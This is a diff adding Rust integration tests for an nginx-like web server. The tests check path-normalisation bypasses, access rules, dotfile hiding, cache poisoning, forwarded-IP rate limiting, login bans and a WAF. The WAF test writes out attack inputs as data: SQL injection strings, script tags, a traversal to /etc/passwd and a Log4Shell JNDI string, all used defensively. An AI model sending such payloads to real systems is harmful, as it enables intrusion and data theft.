@@ -8,13 +8,8 @@ use std::time::Duration;
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tokio::net::{TcpListener, TcpStream};
 
-fn free_port() -> u16 {
-    std::net::TcpListener::bind("127.0.0.1:0")
-        .unwrap()
-        .local_addr()
-        .unwrap()
-        .port()
-}
+mod common;
+use common::free_port;
 
 async fn start(global: &str, src: &str) -> Arc<Server> {
     nginr::init_crypto();
@@ -36,8 +31,11 @@ async fn raw(port: u16, req: &[u8]) -> String {
     s.write_all(req).await.unwrap();
     let mut out = Vec::new();
     let mut buf = [0u8; 16384];
+    // an answer that ends with the connection is waited for, however busy the machine is
+    let ends = req.windows(17).any(|w| w == b"Connection: close");
+    let limit = Duration::from_millis(if ends { 10_000 } else { 700 });
     loop {
-        match tokio::time::timeout(Duration::from_millis(700), s.read(&mut buf)).await {
+        match tokio::time::timeout(limit, s.read(&mut buf)).await {
             Ok(Ok(n)) if n > 0 => out.extend_from_slice(&buf[..n]),
             _ => break,
         }
@@ -263,4 +261,338 @@ async fn silent_upstream_is_given_up_on() {
         let head = String::from_utf8_lossy(&buf[..n]);
         assert!(head.starts_with("HTTP/1.1 504"), "fast lane {fast}: {head}");
     }
+}
+
+async fn status(port: u16, req: &str) -> u16 {
+    raw(port, req.as_bytes())
+        .await
+        .get(9..12)
+        .and_then(|s| s.parse().ok())
+        .unwrap_or(0)
+}
+
+async fn get(port: u16, path: &str) -> u16 {
+    get_with(port, path, "").await
+}
+
+async fn get_with(port: u16, path: &str, extra: &str) -> u16 {
+    status(
+        port,
+        &format!("GET {path} HTTP/1.1\r\nHost: t\r\n{extra}Connection: close\r\n\r\n"),
+    )
+    .await
+}
+
+fn site_files() -> tempfile::TempDir {
+    let d = tempfile::tempdir().unwrap();
+    for (p, text) in [
+        ("index.html", "home"),
+        ("admin/x.txt", "secret"),
+        (".git/config", "g"),
+        (".env", "K=1"),
+        (".well-known/a.txt", "ok"),
+    ] {
+        let p = d.path().join(p);
+        std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+        std::fs::write(p, text).unwrap();
+    }
+    d
+}
+
+/// Every spelling of a protected path is protected.
+#[tokio::test(flavor = "multi_thread")]
+async fn another_spelling_of_a_path_is_the_same_path() {
+    let d = site_files();
+    let root = d.path().display();
+    let hash = bcrypt::hash("pw", 4).unwrap();
+    let (auth, loc, re, strip) = (free_port(), free_port(), free_port(), free_port());
+    let _s = start(
+        "",
+        &format!(
+            ":{auth} {{\n\troot * {root}\n\tbasic_auth /admin/* {{\n\t\ta {hash}\n\t}}\n\tfile_server\n}}\n\
+             :{loc} {{\n\troot * {root}\n\tlocation /admin/ {{\n\t\tdeny all\n\t}}\n\tlocation / {{\n\t\tfile_server\n\t}}\n}}\n\
+             :{re} {{\n\troot * {root}\n\t@a path_regexp ^/admin/\n\trespond @a no 403\n\tfile_server\n}}\n\
+             :{strip} {{\n\thandle_path /api/* {{\n\t\trespond {{path}}\n\t}}\n}}\n"
+        ),
+    )
+    .await;
+    for p in [
+        "/admin/x.txt",
+        "/%61dmin/x.txt",
+        "//admin/x.txt",
+        "/./admin/x.txt",
+        "/admin%2fx.txt",
+        "/a/../admin/x.txt",
+        "/a/%2e%2e/admin/x.txt",
+        "/ADMIN/x.txt",
+    ] {
+        assert_eq!(get(auth, p).await, 401, "basic_auth {p}");
+        // nginx locations are case sensitive
+        if p != "/ADMIN/x.txt" {
+            assert_eq!(get(loc, p).await, 403, "location {p}");
+            assert_eq!(get(re, p).await, 403, "path_regexp {p}");
+        }
+    }
+    assert_eq!(get(auth, "/index.html").await, 200);
+    assert_eq!(get(loc, "/index.html").await, 200);
+    let r = raw(
+        strip,
+        b"GET /%61pi/a%20b HTTP/1.1\r\nHost: t\r\nConnection: close\r\n\r\n",
+    )
+    .await;
+    assert!(r.ends_with("/a%20b"), "{r}");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn access_rules_keep_their_order() {
+    let (a, b, c, d) = (free_port(), free_port(), free_port(), free_port());
+    let list = tempfile::NamedTempFile::new().unwrap();
+    std::fs::write(list.path(), "# bad\n10.0.0.0/8 ; x\n127.0.0.0/8\n").unwrap();
+    let _s = start(
+        "",
+        &format!(
+            ":{a} {{\n\tdeny 127.0.0.1\n\tallow all\n\trespond in\n}}\n\
+             :{b} {{\n\tallow 127.0.0.1\n\thandle /private/* {{\n\t\tdeny all\n\t\trespond in\n\t}}\n\trespond in\n}}\n\
+             :{c} {{\n\tdeny file {}\n\trespond in\n}}\n\
+             :{d} {{\n\tallow 127.0.0.1\n\tdeny all\n\trespond in\n}}\n",
+            list.path().display()
+        ),
+    )
+    .await;
+    assert_eq!(get(a, "/").await, 403);
+    assert_eq!(get(b, "/").await, 200);
+    assert_eq!(get(b, "/private/x").await, 403);
+    assert_eq!(get(c, "/").await, 403);
+    assert_eq!(get(d, "/").await, 200);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn dotfiles_are_not_served() {
+    let d = site_files();
+    let (p, open) = (free_port(), free_port());
+    let root = d.path().display();
+    let _s = start(
+        "",
+        &format!(
+            ":{p} {{\n\troot * {root}\n\tfile_server\n}}\n:{open} {{\n\troot * {root}\n\tfile_server {{\n\t\tdotfiles\n\t}}\n}}\n"
+        ),
+    )
+    .await;
+    for f in ["/.git/config", "/.env", "/%2eenv", "/admin/../.env"] {
+        assert_eq!(get(p, f).await, 404, "{f}");
+    }
+    assert_eq!(get(p, "/.well-known/a.txt").await, 200);
+    assert_eq!(get(open, "/.env").await, 200);
+}
+
+/// A client that hangs up in the middle of a request leaves nothing behind: not a cache
+/// key that can never be filled again, not a place in `max_conns`.
+#[tokio::test(flavor = "multi_thread")]
+async fn an_aborted_request_leaves_nothing_behind() {
+    let l = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let up = l.local_addr().unwrap().port();
+    tokio::spawn(async move {
+        loop {
+            let Ok((mut s, _)) = l.accept().await else {
+                continue;
+            };
+            tokio::spawn(async move {
+                let mut b = [0u8; 4096];
+                while let Ok(n) = s.read(&mut b).await {
+                    if n == 0 {
+                        return;
+                    }
+                    if String::from_utf8_lossy(&b[..n]).contains("/slow") {
+                        tokio::time::sleep(Duration::from_millis(400)).await;
+                    }
+                    let r = "HTTP/1.1 200 OK\r\nCache-Control: max-age=60\r\nContent-Length: 2\r\n\r\nok";
+                    if s.write_all(r.as_bytes()).await.is_err() {
+                        return;
+                    }
+                }
+            });
+        }
+    });
+    let (cache, full, fast) = (free_port(), free_port(), free_port());
+    let _s = start(
+        "",
+        &format!(
+            ":{cache} {{\n\tcache\n\treverse_proxy 127.0.0.1:{up}\n}}\n\
+             :{full} {{\n\treverse_proxy localhost:{up} max_conns=2 {{\n\t\theader_up X-A b\n\t}}\n}}\n\
+             :{fast} {{\n\treverse_proxy http://127.0.0.1:{up} max_conns=20\n}}\n"
+        ),
+    )
+    .await;
+    for port in [cache, full, fast] {
+        for _ in 0..3 {
+            let mut s = TcpStream::connect(("127.0.0.1", port)).await.unwrap();
+            s.write_all(b"GET /slow HTTP/1.1\r\nHost: t\r\n\r\n")
+                .await
+                .unwrap();
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+    }
+    tokio::time::sleep(Duration::from_millis(900)).await;
+    let ask = async |port: u16| {
+        raw(
+            port,
+            b"GET /slow HTTP/1.1\r\nHost: t\r\nConnection: close\r\n\r\n",
+        )
+        .await
+    };
+    assert_eq!(get(full, "/x").await, 200);
+    assert_eq!(get(fast, "/x").await, 200);
+    ask(cache).await;
+    assert!(ask(cache).await.contains("x-cache: HIT"));
+    let open = || -> usize {
+        nginr::proxy::upstream::status_all()
+            .iter()
+            .filter(|u| u.address.ends_with(&format!(":{up}")))
+            .map(|u| u.num_requests)
+            .sum()
+    };
+    for _ in 0..100 {
+        if open() == 0 {
+            break;
+        }
+        tokio::time::sleep(Duration::from_millis(50)).await;
+    }
+    assert_eq!(open(), 0);
+}
+
+/// The port in Host reaches the upstream, so it has to be part of the cache key.
+#[tokio::test(flavor = "multi_thread")]
+async fn cache_is_not_poisoned_by_the_host_port() {
+    let (up, _) = recorder().await;
+    let p = free_port();
+    let _s = start(
+        "",
+        &format!(":{p} {{\n\tcache {{\n\t\tttl 1m\n\t}}\n\treverse_proxy 127.0.0.1:{up}\n}}\n"),
+    )
+    .await;
+    let ask = async |host: &str| {
+        raw(
+            p,
+            format!("GET / HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n").as_bytes(),
+        )
+        .await
+    };
+    assert!(ask("a.test:666").await.contains("x-cache: MISS"));
+    assert!(ask("a.test").await.contains("x-cache: MISS"));
+    assert!(ask("a.test").await.contains("x-cache: HIT"));
+}
+
+/// Behind a trusted proxy each client has its own limits, and a client can not pick one.
+#[tokio::test(flavor = "multi_thread")]
+async fn limits_follow_the_real_client() {
+    let (p, q) = (free_port(), free_port());
+    let site =
+        |p| format!(":{p} {{\n\trate_limit 2r/h\n\tdeny 7.7.7.7\n\trespond {{client_ip}}\n}}\n");
+    let _s = start("\ttrusted_proxies 127.0.0.1\n", &site(p)).await;
+    let _t = start("", &site(q)).await;
+    let ask =
+        async |port, ip: &str| get_with(port, "/", &format!("X-Forwarded-For: {ip}\r\n")).await;
+    for i in 1..6 {
+        assert_eq!(ask(p, &format!("6.6.6.6, 9.9.9.{i}")).await, 200);
+    }
+    assert_eq!(ask(p, "9.9.9.1").await, 200);
+    assert_eq!(ask(p, "1.1.1.1, 9.9.9.1").await, 429);
+    assert_eq!(ask(p, "7.7.7.7").await, 403);
+    // nobody is trusted here: the header changes nothing
+    assert_eq!(ask(q, "7.7.7.7").await, 200);
+    assert_eq!(ask(q, "8.8.8.8").await, 200);
+    assert_eq!(ask(q, "8.8.8.9").await, 429);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn password_guessing_is_limited_and_banned() {
+    let hash = bcrypt::hash("pw", 4).unwrap();
+    let (p, q) = (free_port(), free_port());
+    let auth = format!("\tbasic_auth {{\n\t\ta {hash}\n\t}}\n\trespond in\n");
+    // two clients, so the shared ban table does not reach the other tests
+    let _s = start(
+        "\ttrusted_proxies 127.0.0.1\n",
+        &format!(":{p} {{\n{auth}\trate_limit 3r/h\n}}\n:{q} {{\n\tban 3 in 1m for 1s\n{auth}}}\n"),
+    )
+    .await;
+    let bad = "Authorization: Basic YTp4\r\n";
+    let good = "Authorization: Basic YTpwdw==\r\n";
+    for want in [401, 401, 401, 429] {
+        assert_eq!(get_with(p, "/", bad).await, want);
+    }
+    let from = |ip: &str, auth: &str| format!("X-Forwarded-For: {ip}\r\n{auth}");
+    for want in [401, 401, 401, 403] {
+        assert_eq!(get_with(q, "/", &from("5.5.5.5", bad)).await, want);
+    }
+    // the right password does not help during a ban, and others are not affected
+    assert_eq!(get_with(q, "/", &from("5.5.5.5", good)).await, 403);
+    assert_eq!(get_with(q, "/", &from("5.5.5.6", good)).await, 200);
+    tokio::time::sleep(Duration::from_millis(1100)).await;
+    assert_eq!(get_with(q, "/", &from("5.5.5.5", good)).await, 200);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn waf_stops_attacks_before_the_upstream() {
+    let (up, seen) = recorder().await;
+    let d = site_files();
+    let (fast, full, files, detect) = (free_port(), free_port(), free_port(), free_port());
+    let _s = start(
+        "",
+        &format!(
+            ":{fast} {{\n\twaf {{\n\t\tmax_body 4KB\n\t\tblock_bots ai\n\t}}\n\treverse_proxy 127.0.0.1:{up}\n}}\n\
+             :{full} {{\n\twaf {{\n\t\tmax_body 4KB\n\t\tblock_bots ai\n\t}}\n\treverse_proxy 127.0.0.1:{up} {{\n\t\theader_up X-A b\n\t}}\n}}\n\
+             :{files} {{\n\twaf\n\troot * {}\n\tfile_server\n}}\n\
+             :{detect} {{\n\twaf detect\n\treverse_proxy 127.0.0.1:{up}\n}}\n",
+            d.path().display()
+        ),
+    )
+    .await;
+    let post = |ct: &str, extra: &str, b: &str| {
+        format!(
+            "POST /ok HTTP/1.1\r\nHost: t\r\nContent-Type: {ct}\r\n{extra}Content-Length: {}\r\nConnection: close\r\n\r\n{b}",
+            b.len()
+        )
+    };
+    let form = "application/x-www-form-urlencoded";
+    for port in [fast, full] {
+        assert_eq!(get(port, "/ok?q=hello+world").await, 200);
+        for bad in [
+            "/bad?id=1'+or+'1'='1",
+            "/bad?q=%3Cscript%3E",
+            "/bad/..%2f..%2fetc/passwd",
+            "/.git/config",
+        ] {
+            assert_eq!(get(port, bad).await, 403, "{bad}");
+        }
+        assert_eq!(
+            get_with(port, "/bad", "User-Agent: sqlmap/1\r\n").await,
+            403
+        );
+        assert_eq!(
+            get_with(port, "/bad", "User-Agent: GPTBot/1\r\n").await,
+            403
+        );
+        assert_eq!(
+            get_with(port, "/bad", "Cookie: a=1' or '1'='1\r\n").await,
+            403
+        );
+        assert_eq!(
+            get_with(port, "/bad", "X-A: ${jndi:ldap://x/y}\r\n").await,
+            403
+        );
+        assert_eq!(status(port, &post(form, "", "a=b&c=d")).await, 200);
+        assert_eq!(status(port, &post(form, "", "a=%3Cscript%3E")).await, 403);
+        // longer than what is inspected: refused, not waved through
+        let long = format!("a={}&b=%3Cscript%3E", "x".repeat(8000));
+        assert_eq!(status(port, &post(form, "", &long)).await, 413);
+        // an encoding that can not be undone
+        let e = post(form, "Content-Encoding: secret\r\n", "a=b");
+        assert_eq!(status(port, &e).await, 413);
+    }
+    assert_eq!(get(files, "/index.html").await, 200);
+    assert_eq!(get(files, "/index.html?q=%3Cscript%3E").await, 403);
+    assert_eq!(get(detect, "/seen?q=%3Cscript%3E").await, 200);
+    let seen = seen.lock().unwrap().join("\n");
+    assert!(!seen.contains("/bad"), "{seen}");
+    assert!(seen.contains("/seen"));
 }
